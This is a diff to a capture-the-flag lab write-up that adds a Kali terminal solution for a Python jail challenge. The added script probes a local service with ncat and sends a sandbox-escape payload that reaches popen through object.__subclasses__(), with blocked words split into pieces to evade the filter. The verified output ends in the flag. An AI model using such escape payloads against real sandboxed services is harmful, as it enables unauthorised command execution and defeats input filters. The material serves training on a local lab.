@@ -92,6 +92,41 @@ $ python3 solves/s06_pyjail.py
 
 **Why it works:** the payload never contains a blocked substring: `_wrap_close` and `popen` are assembled from pieces, and the path through `object.__subclasses__()` needs no builtins.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s06 -->
+_File: `challenges/misc/scripts/lab/solves/s06_pyjail.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 06 Python jail from a Kali terminal: probe with ncat, then send the subclasses payload (blocked words split up).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+echo "open('flag.txt')" | ncat 127.0.0.1 61006; echo
+echo "len('x')" | ncat 127.0.0.1 61006; echo
+payload="[c for c in ().__class__.__base__.__subclasses__() if c.__name__ == '_wrap_c'+'lo'+'se'][0].__init__.__globals__['po'+'pen']('cat fl'+'ag.txt').read()"
+echo "$payload" | ncat 127.0.0.1 61006 | tee /tmp/m06; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/m06 | head -1)"
+```
+<!-- END demo-kali s06 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s06 -->
+```text
+$ bash solves/s06_pyjail.sh
+calc> Blocked: ['open', 'flag']
+
+calc> NameError: name 'len' is not defined
+
+calc> FLAG{subclasses_open_every_door}
+
+
+[+] FLAG: FLAG{subclasses_open_every_door}
+```
+<!-- END demo-kali-output s06 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
